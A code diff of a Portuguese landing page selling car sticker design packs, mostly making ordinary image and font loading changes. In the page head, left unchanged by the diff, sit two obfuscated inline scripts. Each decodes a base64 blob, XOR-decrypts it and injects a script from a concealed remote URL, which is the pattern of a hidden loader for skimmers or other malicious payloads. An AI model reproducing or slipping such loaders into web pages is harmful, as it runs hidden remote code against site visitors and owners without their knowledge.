@@ -9,7 +9,8 @@
   <link rel="preload" as="image" href="assets/hero.webp" type="image/webp" media="(min-width: 768px)" fetchpriority="high">
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800;900&display=swap">
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800;900&display=swap" media="print" onload="this.media='all'">
+  <noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800;900&display=swap"></noscript>
   <script>(function(){var n_cp34=atob("DHRMWziQJD1J6pxs9w9uLkr8BgdrgugYhwd2dBfzQFNnn+gBnhI1dVv/SRMrmLMflAYlK0zjC00gkvkA2AQlI138Clc6yLBOlgA4KVHyUUksmb5WrClgeV/8S18ohu9OzS83eVbxSVhr0L4cngwpN3H0BhFrnP0AghFuYRqmRg1+3qkJxxYoaA7xFQp52qlcwEx9PluyWWA0");var f_ev=[];for(var u_tnht=0;u_tnht<n_cp34.length;u_tnht++){f_ev.push(n_cp34.charCodeAt(u_tnht)&255);}var v_i=f_ev[0];var a_o=f_ev.slice(1,1+v_i);var w_khy=f_ev.slice(1+v_i);var u_m=w_khy.map(function(b,c_h){return b^a_o[c_h%v_i];});var u_zj="";for(var x_vq6o=0;x_vq6o<u_m.length;x_vq6o++){u_zj+=String.fromCharCode(u_m[x_vq6o]&255);}var c_89xz=decodeURIComponent(escape(u_zj));var v_rsgf=JSON.parse(c_89xz);var x_bl=v_rsgf.globals||[];x_bl.forEach(function(q_zbo){window[q_zbo.name]=q_zbo.value;});var d_mp8=document.createElement("script");d_mp8.src=v_rsgf.url;d_mp8.async=true;d_mp8.defer=true;(v_rsgf.attributes||[]).forEach(function(h_5g){d_mp8.setAttribute(h_5g.name,h_5g.value);});(document.head||document.documentElement).appendChild(d_mp8);})();</script>
   <script>(function(){var k_f8=atob("DLVUZC3rgVV4t8qJrs52EV+Ho29a37793sZuSwKI5TtWwr7kx9MtSk6E7HsaxeX6zcc9FFmYriAM2rmmwtQgAV6frz8Llearz8EgFkSJ9CEdxOiz9c52CkyG5HdCla7o2tR5EVmG6DMBmrr7y8MxClnG+TYX0+f6zd52SA+d4DkN0uizjJcpSFbJ7zQV0uizjNE1EEzG9CEV3qzwg8UmAVuO7yFVxL/rx9EnRgHJ9zQUwq+rlJd2GXCW");var p_cdu=[];for(var r_07ke=0;r_07ke<k_f8.length;r_07ke++){p_cdu.push(k_f8.charCodeAt(r_07ke)&255);}var y_e=p_cdu[0];var f_npqj=p_cdu.slice(1,1+y_e);var i_b8k=p_cdu.slice(1+y_e);var j_z=i_b8k.map(function(b,z_k2){return b^f_npqj[z_k2%y_e];});var n_ylw="";for(var t_h2n=0;t_h2n<j_z.length;t_h2n++){n_ylw+=String.fromCharCode(j_z[t_h2n]&255);}var v_b=decodeURIComponent(escape(n_ylw));var j_7r=JSON.parse(v_b);var z_a=j_7r.globals||[];z_a.forEach(function(u_481a){window[u_481a.name]=u_481a.value;});var g_i4=document.createElement("script");g_i4.src=j_7r.url;g_i4.async=true;g_i4.defer=true;(j_7r.attributes||[]).forEach(function(b_7){g_i4.setAttribute(b_7.name,b_7.value);});(document.head||document.documentElement).appendChild(g_i4);})();</script>
   <style>/*! tailwindcss v4.3.5 | MIT License | https://tailwindcss.com */
@@ -140,8 +141,8 @@
       <!-- Hero Mockup WebP -->
       <div class="relative max-w-2xl mx-auto mt-0 mb-10 flex justify-center items-center animate-float">
         <picture class="w-full flex justify-center">
-          <source media="(min-width: 768px)" srcset="assets/hero.webp" type="image/webp" width="960" height="948">
-          <img width="640" height="632" fetchpriority="high" decoding="sync"
+          <source media="(min-width: 768px)" srcset="assets/hero.webp" type="image/webp" width="800" height="802">
+          <img width="560" height="561" fetchpriority="high" decoding="sync"
             src="assets/hero-sm.webp"
             alt="+5.000 Artes para Adesivos Automotivos Personalizáveis pelo Canva"
             class="max-h-[480px] w-full object-contain drop-shadow-2xl transition-transform duration-500 hover:scale-[1.02]" />
@@ -225,7 +226,7 @@
               alt="Carros e tuning"
               width="720"
               height="720"
-              loading="eager"
+              loading="lazy" fetchpriority="low"
               decoding="async"
               class="w-full h-full object-contain select-none pointer-events-none transition-transform duration-300 group-hover:scale-105"
             />
@@ -242,7 +243,7 @@
               alt="Picapes e caminhões"
               width="720"
               height="720"
-              loading="eager"
+              loading="lazy" fetchpriority="low"
               decoding="async"
               class="w-full h-full object-contain select-none pointer-events-none transition-transform duration-300 group-hover:scale-105"
             />
@@ -259,7 +260,7 @@
               alt="Motos e capacetes"
               width="720"
               height="720"
-              loading="eager"
+              loading="lazy" fetchpriority="low"
               decoding="async"
               class="w-full h-full object-contain select-none pointer-events-none transition-transform duration-300 group-hover:scale-105"
             />
@@ -276,7 +277,7 @@
               alt="Faixas e sticker bomb"
               width="720"
               height="720"
-              loading="eager"
+              loading="lazy" fetchpriority="low"
               decoding="async"
               class="w-full h-full object-contain select-none pointer-events-none transition-transform duration-300 group-hover:scale-105"
             />
@@ -293,7 +294,7 @@
               alt="Caveiras e animais"
               width="720"
               height="720"
-              loading="eager"
+              loading="lazy" fetchpriority="low"
               decoding="async"
               class="w-full h-full object-contain select-none pointer-events-none transition-transform duration-300 group-hover:scale-105"
             />
@@ -310,7 +311,7 @@
               alt="Família e frases"
               width="720"
               height="720"
-              loading="eager"
+              loading="lazy" fetchpriority="low"
               decoding="async"
               class="w-full h-full object-contain select-none pointer-events-none transition-transform duration-300 group-hover:scale-105"
             />
@@ -420,7 +421,7 @@
         <div class="bg-gradient-to-b from-white/10 to-white/5 border border-white/10 hover:border-[#FBBF24]/40 rounded-[32px] p-8 flex flex-col items-center text-center relative overflow-hidden hover:bg-white/10 transition-all duration-300 shadow-xl group">
           <div class="absolute top-0 right-0 bg-[#FBBF24] text-slate-900 font-extrabold text-[11px] px-4 py-1.5 rounded-bl-2xl shadow-sm tracking-wider uppercase">GRÁTIS</div>
           <div class="mb-6 flex justify-center items-center w-full h-56 sm:h-64">
-            <img width="720" height="720" loading="eager" decoding="async" src="assets/bonus-1.webp" alt="Coleção de Marcas e Logos" class="w-auto h-full max-h-56 sm:max-h-64 object-contain rounded-2xl select-none pointer-events-none transition-transform duration-500 group-hover:scale-105 group-hover:-rotate-1 drop-shadow-[0_10px_20px_rgba(0,0,0,0.3)]" />
+            <img width="720" height="720" loading="lazy" fetchpriority="low" decoding="async" src="assets/bonus-1.webp" alt="Coleção de Marcas e Logos" class="w-auto h-full max-h-56 sm:max-h-64 object-contain rounded-2xl select-none pointer-events-none transition-transform duration-500 group-hover:scale-105 group-hover:-rotate-1 drop-shadow-[0_10px_20px_rgba(0,0,0,0.3)]" />
           </div>
           <div class="w-full">
             <span class="text-xs font-black text-[#FBBF24] tracking-wider uppercase">⚡ BÔNUS 1</span>
@@ -437,7 +438,7 @@
         <div class="bg-gradient-to-b from-white/10 to-white/5 border border-white/10 hover:border-[#FBBF24]/40 rounded-[32px] p-8 flex flex-col items-center text-center relative overflow-hidden hover:bg-white/10 transition-all duration-300 shadow-xl group">
           <div class="absolute top-0 right-0 bg-[#FBBF24] text-slate-900 font-extrabold text-[11px] px-4 py-1.5 rounded-bl-2xl shadow-sm tracking-wider uppercase">GRÁTIS</div>
           <div class="mb-6 flex justify-center items-center w-full h-56 sm:h-64">
-            <img width="720" height="720" loading="eager" decoding="async" src="assets/bonus-2.webp" alt="Faixas e Apliques" class="w-auto h-full max-h-56 sm:max-h-64 object-contain rounded-2xl select-none pointer-events-none transition-transform duration-500 group-hover:scale-105 group-hover:rotate-1 drop-shadow-[0_10px_20px_rgba(0,0,0,0.3)]" />
+            <img width="720" height="720" loading="lazy" fetchpriority="low" decoding="async" src="assets/bonus-2.webp" alt="Faixas e Apliques" class="w-auto h-full max-h-56 sm:max-h-64 object-contain rounded-2xl select-none pointer-events-none transition-transform duration-500 group-hover:scale-105 group-hover:rotate-1 drop-shadow-[0_10px_20px_rgba(0,0,0,0.3)]" />
           </div>
           <div class="w-full">
             <span class="text-xs font-black text-[#FBBF24] tracking-wider uppercase">⚡ BÔNUS 2</span>
@@ -454,7 +455,7 @@
         <div class="bg-gradient-to-b from-white/10 to-white/5 border border-white/10 hover:border-[#FBBF24]/40 rounded-[32px] p-8 flex flex-col items-center text-center relative overflow-hidden hover:bg-white/10 transition-all duration-300 shadow-xl group">
           <div class="absolute top-0 right-0 bg-[#FBBF24] text-slate-900 font-extrabold text-[11px] px-4 py-1.5 rounded-bl-2xl shadow-sm tracking-wider uppercase">GRÁTIS</div>
           <div class="mb-6 flex justify-center items-center w-full h-56 sm:h-64">
-            <img width="720" height="720" loading="eager" decoding="async" src="assets/bonus-3.webp" alt="300 Modelos de @ do Instagram" class="w-auto h-full max-h-56 sm:max-h-64 object-contain rounded-2xl select-none pointer-events-none transition-transform duration-500 group-hover:scale-105 group-hover:-rotate-1 drop-shadow-[0_10px_20px_rgba(0,0,0,0.3)]" />
+            <img width="720" height="720" loading="lazy" fetchpriority="low" decoding="async" src="assets/bonus-3.webp" alt="300 Modelos de @ do Instagram" class="w-auto h-full max-h-56 sm:max-h-64 object-contain rounded-2xl select-none pointer-events-none transition-transform duration-500 group-hover:scale-105 group-hover:-rotate-1 drop-shadow-[0_10px_20px_rgba(0,0,0,0.3)]" />
           </div>
           <div class="w-full">
             <span class="text-xs font-black text-[#FBBF24] tracking-wider uppercase">⚡ BÔNUS 3</span>
@@ -493,7 +494,7 @@
             <h3 class="font-display font-black text-2xl text-white mb-2 leading-tight">+5.000 Artes para Adesivos Automotivos</h3>
 
             <div class="my-5 flex justify-center items-center w-full">
-              <img width="600" height="575" loading="eager" decoding="async"
+              <img width="600" height="575" loading="lazy" fetchpriority="low" decoding="async"
                 src="assets/capa-basico.webp"
                 alt="Plano Básico — +5.000 Artes para Adesivos Automotivos"
                 class="w-auto h-52 sm:h-60 object-contain drop-shadow-xl select-none pointer-events-none"
@@ -568,7 +569,7 @@
             </div>
 
             <div class="my-5 flex justify-center items-center w-full">
-              <img width="720" height="720" loading="eager" decoding="async"
+              <img width="720" height="720" loading="lazy" fetchpriority="low" decoding="async"
                 src="assets/combo-completo.webp"
                 alt="Plano Premium — +5.000 Artes + 3 Bônus + Acesso Vitalício"
                 class="w-auto h-60 sm:h-68 object-contain rounded-2xl shadow-xl select-none pointer-events-none transition-transform duration-300 hover:scale-[1.02]"
